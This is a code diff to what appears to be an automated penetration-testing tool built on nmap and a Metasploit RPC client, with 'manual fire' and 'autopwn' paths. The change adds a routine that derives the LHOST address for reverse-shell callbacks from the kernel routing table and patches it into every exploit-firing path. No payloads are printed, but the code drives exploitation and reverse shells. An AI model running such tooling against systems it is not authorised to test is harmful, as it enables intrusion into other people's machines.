@@ -176,6 +176,7 @@ import time
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import urlparse, parse_qs, unquote
 
+import msf
 from state import (RunState, HostState, Candidate, TERMINAL_STATES, TOOL, VERSION)
 from scanner import Scanner, ScanConfig, NmapError
 from msf import (MsfClient, MsfConfig, MsfUnavailable, RANK_VALUES,
@@ -1117,7 +1118,7 @@ def _manual_fire(host, ip, module, port, payload_name, options):
         if not payloads:
             return None, "blocked", "no compatible payload"
         payload = cl.modules.use("payload", payloads[0])
-        lhost = msf.cfg.lhost or _lhost_for(ip)
+        lhost = msf.cfg.lhost or _lhost_for_target(ip)
         if not lhost:
             return None, "blocked", "could not derive LHOST"
         _set_opt(exploit, "RHOSTS", ip)
@@ -1445,6 +1446,30 @@ def _is_wsl():
         return "microsoft" in s or "wsl" in s
     except OSError:
         return False
+
+
+def _lhost_for_target(target):
+    """LHOST to advertise for a reverse callback from `target`: the source IP of
+    the kernel route to it. Uses `ip route get`, which reads the routing table
+    (FIB) directly - reliable under WSL mirrored networking, where the engine's
+    UDP-connect source probe can return the wrong interface (e.g. the Tailscale
+    /32). Falls back to that probe if `ip` is unavailable or has no answer."""
+    try:
+        r = subprocess.run(["ip", "-o", "route", "get", target],
+                           stdin=subprocess.DEVNULL, stdout=subprocess.PIPE,
+                           stderr=subprocess.DEVNULL, timeout=5, text=True)
+        m = re.search(r"\bsrc\s+([0-9a-fA-F.:]+)", r.stdout)
+        if m:
+            return m.group(1)
+    except (OSError, subprocess.SubprocessError):
+        pass
+    return _lhost_for(target)
+
+
+# Make every fire path route-aware. The engine's fire()/retest_fire() and the
+# autopwn pipeline resolve the module-global _lhost_for at call time, so patching
+# it here fixes LHOST selection for manual fires and autopwn alike.
+msf._lhost_for = _lhost_for_target
 
 
 def _rpc_connect_host():
